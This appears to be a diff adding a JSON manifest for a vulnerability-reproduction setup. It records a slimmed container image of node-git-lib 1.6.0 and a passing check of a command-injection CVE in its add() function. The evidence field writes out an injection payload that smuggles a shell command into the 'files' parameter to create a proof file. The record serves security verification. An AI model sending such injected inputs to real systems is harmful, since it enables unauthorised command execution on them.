@@ -1,0 +1,42 @@
+{
+  "schema": 1,
+  "software": "node-git-lib",
+  "version": "1.6.0",
+  "image": {
+    "tag": "node-git-lib:1.6.0",
+    "digest": "sha256:54dfb75639cd65302205d503876c8e845a63d056d793e327e1b3c87e16d3d234",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 343024448,
+      "after_bytes": 135804122,
+      "methods": [
+        "multi-stage-build",
+        "scratch-runtime-base",
+        "offline-tarball-deps",
+        "prune-node-modules-tests-docs",
+        "drop-npm-corepack-node-headers",
+        "copy-chown-no-extra-layer"
+      ],
+      "verified_digest": "sha256:54dfb75639cd65302205d503876c8e845a63d056d793e327e1b3c87e16d3d234"
+    },
+    "tar_sha256": "e68c1905d3630c34a090f8469243763c0696aa9f3c5e7f8640d9ab7a1ea1703b",
+    "tar_bytes": 136308736
+  },
+  "cves": [
+    {
+      "id": "CVE-2020-37295",
+      "title": "CVE-2020-37295 — git-lib (node-git-lib) 1.6.0 add() 拼接 files 参数导致 git add 命令注入（CWE-78）",
+      "verdict": "PASS",
+      "evidence": "git-lib 1.6.0 add() shell injection: POST /add {\"files\":\"note.txt; printf %s '<nonce>' > pwn-RV-c1b736ad606805c470ccfe7a.txt\"} -> /note?name=pwn-RV-c1b736ad606805c470ccfe7a.txt HTTP 200 content==nonce; controls: /healthz=git-lib 1.6.0, proof file 404 before trigger, safe add note.txt ok=true left proof absent; nonce=RV-c1b736ad606805c470ccfe7a",
+      "poc": "poc/cve-2020-37295.py",
+      "report": "REPORT-CVE-2020-37295.md",
+      "verified_on": "sha256:54dfb75639cd65302205d503876c8e845a63d056d793e327e1b3c87e16d3d234",
+      "verified_at": "2026-12-26T03:37:47Z",
+      "nonce": "RV-c1b736ad606805c470ccfe7a",
+      "pcap": "evidence/CVE-2020-37295.pcap",
+      "pcap_sha256": "4b54fd287df8bf1a8b0987fec41e4d68557e372e4831e7b4f752511a6328d2b5",
+      "pcap_packets": 75
+    }
+  ]
+}
